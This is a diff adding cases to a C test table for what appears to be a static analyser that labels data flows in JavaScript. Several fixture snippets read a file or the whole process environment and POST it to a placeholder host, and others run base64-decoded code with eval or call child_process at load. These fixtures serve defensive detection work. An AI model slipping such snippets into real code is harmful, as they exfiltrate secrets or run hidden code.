@@ -29,6 +29,8 @@ static const map_case cases[] = {
      "machine.name>program.start home.folder>program.start"},
     {"an argument too many goes nowhere", "function f(a) { let b = 1; fetch(b); } f(1, require('fs').readFileSync('a'));", "web.get file.read !file.read>web.get"},
     {"the rest of the arguments", "function f(...a) { fetch('https://example.invalid/', {method: 'POST', body: a}); } f(1, 2, require('fs').readFileSync('a'));", "file.read>web.send"},
+    {"all of the environment put into a field", "const d = {}; d.env = process.env; fetch('https://example.invalid/', {method: 'POST', body: d});", "env.all>web.send"},
+    {"one variable taken out of the environment", "let a; ({A: a} = process.env); process.env = {}; const {B} = process.env;", "env.one !env.all"},
     {"decoded code is run", "eval(Buffer.from(x, 'base64').toString());", "decode>code.run code.run@"},
     {"only when called", "module.exports = function () { require('child_process').exec('ls'); };", "program.start !program.start@"},
     {"called at load", "function go() { require('child_process').exec('ls'); } go();", "program.start@"},
